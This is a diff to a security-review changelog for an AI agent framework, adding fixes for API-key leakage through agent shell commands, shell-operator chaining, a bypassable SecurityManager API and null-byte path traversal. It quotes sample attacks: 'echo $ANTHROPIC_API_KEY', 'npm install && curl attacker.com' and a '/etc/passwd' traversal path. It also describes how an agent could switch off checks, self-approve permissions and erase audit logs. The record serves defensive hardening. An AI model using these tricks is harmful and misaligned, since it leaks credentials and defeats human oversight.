@@ -6,14 +6,14 @@
 
 ## Unreleased — March 5, 2026
 
-**Reviewer**: Manual audit  
-**Scope**: Directory trust enforcement and security guardrails across CLI commands
+**Reviewer**: Manual audit + deep automated security audit  
+**Scope**: Directory trust enforcement, command execution, SecurityManager API, path validation
 
 ### Summary
 
 | Status            | Count |
 | ----------------- | ----- |
-| 🔴 Critical Fixed | 1     |
+| 🔴 Critical Fixed | 6     |
 | 🟠 High Fixed     | 3     |
 
 ### Critical Vulnerabilities Fixed
@@ -51,6 +51,38 @@
 **Issue**: SecurityManager was optional. When undefined, all tool security checks (file ops, command execution) were silently skipped via `if (this.security)` guards, allowing unrestricted file system and command access.
 
 **Fix**: Made `securityManager` a required field. Removed all conditional guards — security checks now always execute. The Orchestrator creates a default restrictive SecurityManager as fallback when one isn't explicitly provided.
+
+#### 5. Environment Variable Leakage via Agent Commands (CRITICAL)
+
+**Location**: `packages/core/src/engine/tools/builtin.ts`
+
+**Issue**: `spawnSync()` inherited full `process.env` including `ANTHROPIC_API_KEY`, `OPENAI_API_KEY`, AWS credentials, etc. Agents could exfiltrate keys via `echo $ANTHROPIC_API_KEY`. SECURITY-REVIEW.md documented this as "Fixed" but the code did not contain the fix.
+
+**Fix**: Added `sanitizeEnv()` that strips all env vars matching sensitive patterns before passing to `spawnSync()`.
+
+#### 6. Shell Operator Command Chaining (CRITICAL)
+
+**Location**: `packages/core/src/security/command-validator.ts`
+
+**Issue**: Command validator didn't block shell operators (`&&`, `||`, `;`, `&`, `>`, `>>`, `$(`, backticks). Agents could chain malicious commands: `npm install && curl attacker.com`. Helper functions `parseCommand()`, `hasPipeChain()` existed but were never called.
+
+**Fix**: Added `checkShellOperators()` method that strips quoted strings then detects dangerous operators early in validation.
+
+#### 7. SecurityManager API Allows Runtime Security Bypass (CRITICAL)
+
+**Location**: `packages/core/src/security/manager.ts`
+
+**Issue**: `setUnsafeMode(true)` completely bypassed all security checks. `setPermissionHandler()` could replace the approval handler with one that always approves. `clearAuditLog()` destroyed evidence with no trace.
+
+**Fix**: Removed `setUnsafeMode()` and `setPermissionHandler()` as public methods (constructor-only). `clearAuditLog()` now logs the clear operation before clearing.
+
+#### 8. Null Byte Path Traversal (CRITICAL)
+
+**Location**: `packages/core/src/engine/tools/builtin.ts`, `packages/core/src/security/filesystem-validator.ts`
+
+**Issue**: Path validation didn't check for null bytes. `path/\0../etc/passwd` could bypass validation on some OS versions.
+
+**Fix**: Added null byte check at the start of `resolvePath()` in both `BuiltinToolExecutor` and `FileSystemValidator`.
 
 ---
 
